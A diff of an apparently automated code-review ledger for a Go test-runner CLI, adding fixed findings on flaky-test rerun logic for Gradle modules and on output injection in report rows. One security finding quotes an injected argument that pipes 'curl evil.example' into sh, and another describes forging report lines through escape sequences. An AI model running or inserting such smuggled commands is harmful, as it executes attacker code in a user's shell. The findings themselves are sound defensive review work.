@@ -936,16 +936,342 @@
       "severity": "AMBER",
       "test": "TestAnAuthorWrittenDirCannotForgeALineOfTheFlakyReport",
       "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "a4a1d34fa682aaf7a048976d1f9a1bc26b391cab",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/flaky/rerun.go:451-490",
+        "source/cli/internal/flaky/rerun.go:625-634",
+        "source/cli/internal/flaky/newtests.go:219-230"
+      ],
+      "finding": {
+        "category": "correctness",
+        "failure_scenario": "A gradle-kotlin component has modules app and lib. app/src/test/kotlin/p/T.kt already declares p.T.ships and is unchanged. The change adds lib/src/test/kotlin/p/T.kt, also declaring p.T.ships, and lib's tests do not run under the declared test_tasks (for example test_tasks: [\":app:test\"]). NewTests returns only lib's test. Run 1 holds app/build/test-results/test/TEST-p.T.xml, so classRan(\"p.T\") is true. The filter --tests p.T.ships reruns app's test, and casesNear drops nothing because no other entry in tests shares the method. compare returns Agreed on app's case. In shownToRun, `alone` stays true, so the result stays Agreed and flakyRow prints pass with \"1 new test(s), 2 runs each\" for a lib test that never ran. The same happens with an existing src/test class and a new src/integrationTest copy whose task is not run. Reached from FlakyGate.examine (source/cli/internal/test/run/flaky.go:237).\n\nDo not treat \"alone among the new tests\" as proof that the test ran. When the component uses the Gradle layout, require a run 1 report from testModule(t) that holds the class, or restrict the cases to that module. If the only matching reports belong to another known module, return Unmeasured. Alternatively, have NewTests also pass along existing declarations of the same class and method.",
+        "fingerprint": "4a0bc264b49b",
+        "issue": "shownToRun and casesNear only detect a second declaration of a class and method among the NEW tests passed to Rerun. If the other declaration already existed (unchanged file, or a changed file where that method is not new), the new test counts as the sole declaration, even when its own module's report never recorded the class. The gate then reports `pass` for a test neither run executed. This breaks the ARCHITECTURE.md invariant \"a gate that could not run is never shown as one that passed\". The reverse also happens: a flake in the old module's test is reported as a finding on the new file.",
+        "origin": "introduced",
+        "path": "source/cli/internal/flaky/rerun.go",
+        "reviewed_head": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
+        "roots": [
+          5122146573
+        ],
+        "severity": "RED",
+        "start_line": 483
+      },
+      "fingerprint": "4a0bc264b49b",
+      "fix_files": [
+        "source/cli/internal/flaky/rerun.go",
+        "source/cli/internal/flaky/rerun_test.go",
+        "source/cli/internal/runner/gradle.go",
+        "source/cli/internal/runner/gradle_test.go",
+        "source/cli/internal/test/run/run.go",
+        "source/cli/internal/test/run/flaky.go",
+        "source/cli/internal/test/run/flaky_test.go",
+        ".agentic-toolkit/definitions/references/components.md",
+        ".github/assert-gradle-fixture.py"
+      ],
+      "gap_because": null,
+      "harm": "silent",
+      "issue": null,
+      "lands_on": {
+        "commit": "77f51919331e8e5642cf84adaf994e0b51119366",
+        "fingerprints": [
+          "2a80b1eb9e47"
+        ]
+      },
+      "line": 483,
+      "loses": "The author and reviewers of a Kotlin change: the flaky row says a new test ran twice and passed when it never ran, or blames the new file for another module's flaky test.",
+      "needs": [
+        {
+          "condition": "another file in the component already declares the same class and method",
+          "line": "source/cli/internal/flaky/rerun.go:431"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 2,
+      "path": "source/cli/internal/flaky/rerun.go",
+      "reachable_by": "source/cli/internal/test/run/flaky.go:197",
+      "reason": "Follows from the code. NewTests returns only tests new in changed files, so an existing declaration of the same class and method is never in `tests`. classRan accepts the class from any module's report, casesNear drops nothing because no other entry shares the method, and shownToRun returns true while `alone` holds. The existing test's agreement is reported as the new test's pass. With the default `test` task this happens for a new copy in src/integrationTest. When both modules run, a flake in the old test is reported on the new file. Lands on 77f5191 (casesNear, shownToRun, testModule).",
+      "redesign": true,
+      "risk": null,
+      "severity": "RED",
+      "test": "TestAKotlinTestWhoseClassAnotherModuleDeclaresIsNotExamined",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "a4a1d34fa682aaf7a048976d1f9a1bc26b391cab",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/flaky/rerun.go:365-375",
+        "source/cli/internal/flaky/rerun.go:383-389",
+        "source/cli/internal/flaky/rerun.go:415-420",
+        "source/cli/internal/flaky/rerun.go:701-702"
+      ],
+      "finding": {
+        "category": "correctness",
+        "failure_scenario": "Class p.CalcTest already has `@ParameterizedTest(name = \"add({0},{1})\") fun sums(...)`, reported as \"add(1,2)\". The change adds `@Test fun add()`, reported as \"add()\". The rerun filter p.CalcTest.add produces only \"add()\". casesOf adds run 1's \"add(1,2)\" because it carries the prefix `add(`. compare finds no run 2 outcome for it and returns Unmeasured (\"the rerun's report does not record it\"), which outranks Agreed in compareCases. The row reports the test as not measured. An existing `@DisplayName(\"add\")` test triggers it too, through the empty-rest branch.\n\nWhen the exact JUnit 5 form (`name()` or `name(Type, ...)`) is present in both runs, do not let a run-1-only key that merely shares the prefix downgrade the result. Alternatively, exclude keys that an existing declaration in the file could account for.",
+        "fingerprint": "1ed1331d3ae3",
+        "issue": "carries treats any case of the class whose reported text is the method's name, or starts with it followed by `(` or `[`, as the test's own. Gradle reports display names in the same attribute, so an existing test's display name can be claimed by a new test. The filtered rerun never selects that existing test, so the claimed case is always missing from run 2. The new test, and with it the whole flaky row, becomes unmeasured although it ran twice and agreed.",
+        "origin": "introduced",
+        "path": "source/cli/internal/flaky/rerun.go",
+        "reviewed_head": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
+        "roots": [
+          5122146577
+        ],
+        "severity": "AMBER",
+        "start_line": 374
+      },
+      "fingerprint": "1ed1331d3ae3",
+      "fix_files": [
+        "source/cli/internal/flaky/rerun.go",
+        "source/cli/internal/flaky/rerun_test.go",
+        "source/cli/internal/runner/gradle.go",
+        ".agentic-toolkit/definitions/references/components.md"
+      ],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "lands_on": {
+        "commit": "a951a32258b0404259d5f2e360f7fdd5debee407",
+        "fingerprints": [
+          "a76d16d53b74"
+        ]
+      },
+      "line": 374,
+      "loses": "The author of a Kotlin change: a new test that ran twice and agreed is reported as not measured, and the component's whole flaky row becomes unmeasured.",
+      "needs": [
+        {
+          "condition": "another test of the class has a display name equal to, or starting with, the new method's name",
+          "line": "source/cli/internal/flaky/rerun.go:374"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 2,
+      "path": "source/cli/internal/flaky/rerun.go",
+      "reachable_by": ".agentic-toolkit/definitions/references/components.md:590",
+      "reason": "Follows from the code. carries accepts any case of the class whose text is the method's name or starts with it and `(` or `[`, and casesOf adds every such key from run 1. An existing test displayed as `add(1,2)` or `add` is claimed by a new `add`. The rerun is filtered to the new method, so that key is missing from run 2, compare returns Unmeasured, and compareCases ranks that above Agreed. Lands on a951a32 and 1cb463f (carries, casesOf, compareCases).",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestWhatAGradleRerunEstablishes/another_test_shown_as_its_name",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "a4a1d34fa682aaf7a048976d1f9a1bc26b391cab",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/flaky/rerun.go:437-440",
+        "source/cli/internal/flaky/rerun.go:453-457",
+        "source/cli/internal/flaky/rerun.go:472-479"
+      ],
+      "finding": {
+        "category": "correctness",
+        "failure_scenario": "The component is at \".\" with modules src/app and src/lib, and the change adds p.T.ships in src/app/src/test/kotlin/p/T.kt and src/lib/src/test/kotlin/p/T.kt. testModule returns \"\" for both, because \"/src/app/src/test/...\" is cut at the leading /src/. reportModule returns \"/src/app\" and \"/src/lib\". casesNear sees equal modules and excludes nothing, so both tests are compared over both reports. If lib's test flips, app's stable test is also marked Disagreed and gets its own finding. If both agree, shownToRun returns false and both are reported unmeasured, although each module's report shows its test ran.\n\nCut at the `src/<test set>/` segment that kotlinTestFile recognises, or at the last \"/src/\" followed by a test source set name, and add a test with modules under src/.",
+        "fingerprint": "efcdfecf0f8d",
+        "issue": "testModule cuts the path at the FIRST \"/src/\", while the source set is at the last `src/<set>/`. For modules that live under a directory named src, every module collapses to the same wrong prefix, which never equals reportModule's answer. Two modules declaring one class and method are then treated as one module, so a disagreement in one is also reported as a failing finding on the other, and agreeing tests become unmeasured.",
+        "origin": "introduced",
+        "path": "source/cli/internal/flaky/rerun.go",
+        "reviewed_head": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
+        "roots": [
+          5122146580
+        ],
+        "severity": "AMBER",
+        "start_line": 438
+      },
+      "fingerprint": "efcdfecf0f8d",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "lands_on": {
+        "commit": "77f51919331e8e5642cf84adaf994e0b51119366",
+        "fingerprints": [
+          "2a80b1eb9e47"
+        ]
+      },
+      "line": 438,
+      "loses": "An author of a component laid out under a src directory: a finding or an unmeasured row that is wrong.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 2,
+      "path": "source/cli/internal/flaky/rerun.go",
+      "reachable_by": "source/cli/internal/test/run/flaky.go:197",
+      "reason": "The module-path matching this defect lives in is deleted by the redesign for 4a0bc264b49b, so the defect is closed by that commit.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestAKotlinClassTwoFilesDeclareIsAmbiguous",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:output-injection",
+      "commit": "bbecea44f0c6c828f839005d337e2ab5cc8b1635",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/flaky/rerun.go:661-666",
+        "source/cli/internal/test/run/flaky.go:419",
+        "source/cli/internal/component/component.go:735-741"
+      ],
+      "finding": {
+        "category": "security:output-injection",
+        "failure_scenario": "A pull request declares a go-test component in .lydite/components.yml whose `dir` contains a newline and an ESC sequence. I saw no control-character check in the component package: a search there for IsPrint, IsControl, ContainsAny and Reportable found nothing. The change adds one new test. During run 1 the suite replaces the rerun report's parent directory with a regular file, or makes it unwritable. Under --gate-flaky, os.MkdirAll then fails with an error such as `mkdir /w/x\\n\\x1b[32m\u2713 flaky(app) ...: not a directory`. That becomes Why, flakyRow appends `<test> was not examined: <Why>`, and ui.Row.render prints it with the line break and escape intact. A forged row appears beside the real verdict.\n\nWrap both errors in gitdiff.Reportable(err.Error()), as the ClearReports and ReadRun branches of the same function do.",
+        "fingerprint": "d81452fae032",
+        "issue": "Two of rerunScope's four error reasons put a raw os error into Result.Why, and flakyRow appends Why to a row detail unescaped. An os.PathError includes the full path, which contains the component's `dir`. The change's author writes that value in .lydite/components.yml. This breaks .agentic-toolkit/definitions/rules/render-author-written-text-in-a-report-through-gitdiff-reportable.md. The change wraps the other two reasons in this function in gitdiff.Reportable and leaves these two raw, so Go, Rust and Vitest components can still forge lines in the flaky report. The author already runs code in this job, and its own output reaches the log, so the gain is limited to lines that look like lydite's own verdict rows. Worth closing where the error becomes text.",
+        "origin": "preexisting",
+        "path": "source/cli/internal/flaky/rerun.go",
+        "reviewed_head": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
+        "roots": [
+          5122146584
+        ],
+        "severity": "AMBER",
+        "start_line": 665
+      },
+      "fingerprint": "d81452fae032",
+      "fix_files": [
+        "source/cli/internal/flaky/rerun.go",
+        "source/cli/internal/flaky/rerun_test.go"
+      ],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "line": 665,
+      "loses": "Whoever reads the flaky report: lines written by the change's author can appear beside the verdict as if lydite wrote them.",
+      "needs": [
+        {
+          "condition": "the component's dir holds a line break or control character",
+          "line": "source/cli/internal/component/component.go:735"
+        },
+        {
+          "condition": "the rerun's report directory cannot be made, or the old report cannot be removed",
+          "line": "source/cli/internal/flaky/rerun.go:661"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "preexisting",
+      "outcome": "fixed",
+      "pass": 2,
+      "path": "source/cli/internal/flaky/rerun.go",
+      "reachable_by": "source/cli/internal/test/run/flaky.go:239",
+      "reason": "Lines 662 and 665 put a raw os error, which includes the component's directory, into Why. flakyRow appends Why to a row detail as it is. validateDir rejects only absolute, home and escaping paths, so a line break or escape sequence in dir is accepted. The other two reasons in this function already use gitdiff.Reportable. The author can already print to this log, so little is gained, but one small change with an idiom already in the function closes the gap where it starts.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestAnAuthorWrittenDirCannotForgeALineOfTheReasonNoRerunRan",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:output-injection",
+      "commit": "ba6f06af1356bdfaad24dd61b3d8979740b8b82f",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/test/run/run.go:556",
+        ".agentic-toolkit/definitions/rules/render-a-command-a-report-shows-as-bash-words.md:1"
+      ],
+      "finding": {
+        "category": "security:output-injection",
+        "failure_scenario": "A pull request edits .lydite/components.yml so a gradle-kotlin component has `args: [\"-Pnote=x; curl evil.example | sh\"]`, or an argument containing a newline and an escape sequence, and makes its suite fail. runComponent reaches the !res.Ok() branch, and Failure puts `./gradlew -Pnote=x; curl evil.example | sh --no-daemon ... in .` into the row detail. A maintainer who copies that command to reproduce the failure runs the text after `;` in their own shell. With a newline in the argument, the terminal report instead shows an extra line that looks like one of lydite's rows.\n\nExport flaky's commandText from a shared place, for example as a method on runner.Invocation. Use it here with gitdiff.Reportable(c.Dir), so there is one renderer for shown commands.",
+        "fingerprint": "481493e1ea7b",
+        "issue": "The failing-suite row shows the suite's command as a plain space join of the argv, followed by the raw component dir. Both `args` and `dir` are written by the change's author in .lydite/components.yml. This breaks .agentic-toolkit/definitions/rules/render-author-written-text-in-a-report-through-gitdiff-reportable.md. It is also the exact form marked \"wrong\" in the rule this change adds, render-a-command-a-report-shows-as-bash-words.md, which applies to any row detail showing a command to run. The change escapes the rerun command and dir in the flaky row, but the same values printed for the same component here stay raw. The author already controls the suite output printed under this row, so the gain is limited to forged report lines and a pasted command that runs differently from the one lydite ran.",
+        "origin": "preexisting",
+        "path": "source/cli/internal/test/run/run.go",
+        "reviewed_head": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
+        "roots": [
+          5122146683
+        ],
+        "severity": "AMBER",
+        "start_line": 1
+      },
+      "fingerprint": "481493e1ea7b",
+      "fix_files": [
+        "source/cli/internal/runner/reports.go",
+        "source/cli/internal/runner/reports_test.go",
+        "source/cli/internal/flaky/rerun.go",
+        "source/cli/internal/flaky/rerun_test.go",
+        "source/cli/internal/test/run/run.go",
+        "source/cli/internal/test/run/run_test.go",
+        ".agentic-toolkit/definitions/rules/render-a-command-a-report-shows-as-bash-words.md"
+      ],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "line": 1,
+      "loses": "Whoever copies the command from a failed suite's row: it can run something other than what lydite ran, including shell text the change's author wrote. Readers of the row can also be shown forged lines.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "preexisting",
+      "outcome": "fixed",
+      "pass": 2,
+      "path": "source/cli/internal/test/run/run.go",
+      "reachable_by": "source/cli/internal/test/run/run.go:556",
+      "reason": "The defect is at run.go:556, not line 1. The failing-suite row joins argv with spaces and appends the raw dir, which is the form the rule render-a-command-a-report-shows-as-bash-words marks wrong. An ordinary argument such as -run 'TestA|TestB' already shows a command that runs differently when pasted, and an author-written one can hold shell syntax or a line break.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestAFailingRowsCommandAndDirAreOnePrintableLine",
+      "tracked": null
+    },
+    {
+      "category": "performance",
+      "commit": null,
+      "decision": null,
+      "dismissal_check": null,
+      "escalation": null,
+      "fingerprint": "4a0f2dfc4352",
+      "fix_files": [],
+      "line": 334,
+      "origin": "introduced",
+      "outcome": "left",
+      "pass": 2,
+      "path": "source/cli/internal/flaky/rerun.go",
+      "reason": "",
+      "severity": "GREEN"
     }
   ],
   "max": 5,
-  "open": {
-    "head": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
-    "pass": 2,
-    "review_base": "ada74b36135b89bffd4fdd7bea87f8250f53976d",
-    "started": "2027-01-02T11:28:46Z",
-    "step": "pass"
-  },
+  "open": null,
   "origin_base": "165fe70f0e53346573961fb0771d79f025e1ffca",
   "phase": "pr",
   "steps": [
@@ -977,6 +1303,27 @@
       "head_before": "ada74b36135b89bffd4fdd7bea87f8250f53976d",
       "pass": 1,
       "recorded": "2027-01-02T11:24:23Z",
+      "step": "pass",
+      "unfixed": [],
+      "warnings": []
+    },
+    {
+      "commits": [
+        "a4a1d34fa682aaf7a048976d1f9a1bc26b391cab",
+        "bbecea44f0c6c828f839005d337e2ab5cc8b1635",
+        "ba6f06af1356bdfaad24dd61b3d8979740b8b82f"
+      ],
+      "fingerprints": [
+        "1ed1331d3ae3",
+        "481493e1ea7b",
+        "4a0bc264b49b",
+        "d81452fae032",
+        "efcdfecf0f8d"
+      ],
+      "head_after": "ba6f06af1356bdfaad24dd61b3d8979740b8b82f",
+      "head_before": "00d1e9ba2246599c40090e49ef0baca5dfecc412",
+      "pass": 2,
+      "recorded": "2027-01-02T11:41:43Z",
       "step": "pass",
       "unfixed": [],
       "warnings": []
